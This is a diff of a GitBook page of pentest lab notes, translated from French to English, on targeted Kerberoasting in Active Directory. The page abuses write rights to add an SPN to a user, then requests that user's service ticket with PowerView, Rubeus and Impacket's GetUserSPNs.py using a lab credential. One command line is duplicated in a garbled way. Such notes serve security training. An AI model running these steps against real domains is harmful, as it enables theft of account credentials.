@@ -1,30 +1,50 @@
 ---
+description: >-
+  Active Directory security notes for Kerberoasting via SPN Modification, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
 icon: ticket
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Kerberoasting via modification d’un SPN
+# Kerberoasting via SPN Modification
 
-### Principe
+### Principle
 
-Si on possède des droits d’écriture sur un utilisateur, par exemple :
+If you have write rights on a user, for example:
 
 ```
 GenericWriteGenericAllWriteProperty
 ```
 
-on peut lui ajouter un SPN.
+we can add an SPN to it.
 
-Une fois le SPN ajouté, ce compte devient kerberoastable.
+Once the SPN is added, this account becomes kerberoastable.
 
-### Exemple avec `evy.marnia`
+### Example with `evy.marnia`
 
-Dans ton lab, on imagine que `user1` possède un droit d’écriture sur :
+In your lab, we imagine that `user1` has write permission on:
 
 ```bash
 evy.marnia
 ```
 
-On ajoute un SPN :
+We add an SPN:
 
 {% code overflow="wrap" %}
 ```bash
@@ -32,7 +52,7 @@ Set-DomainObject -Identity evy.marnia -Set @{serviceprincipalname='test/testing'
 ```
 {% endcode %}
 
-### Vérifier la création du SPN
+### Check the creation of the SPN
 
 {% code overflow="wrap" %}
 ```powershell
@@ -40,11 +60,11 @@ Get-NetUser -SPN Get-NetUser -SPN | select serviceprincipalname
 ```
 {% endcode %}
 
-On doit voir le SPN ajouté :
+We should see the SPN added:
 
 <figure><img src="../../.gitbook/assets/image (3286).png" alt=""><figcaption></figcaption></figure>
 
-### Récupérer le ticket avec Rubeus
+### Collect the ticket with Rubeus
 
 {% code overflow="wrap" %}
 ```bash
@@ -52,7 +72,7 @@ On doit voir le SPN ajouté :
 ```
 {% endcode %}
 
-### Récupérer le ticket avec Impacket
+### Retrieve the ticket with Impacket
 
 ```bash
 GetUserSPNs.py whoami.local/user1:'Password1234' -dc-ip 172.16.0.100 -request
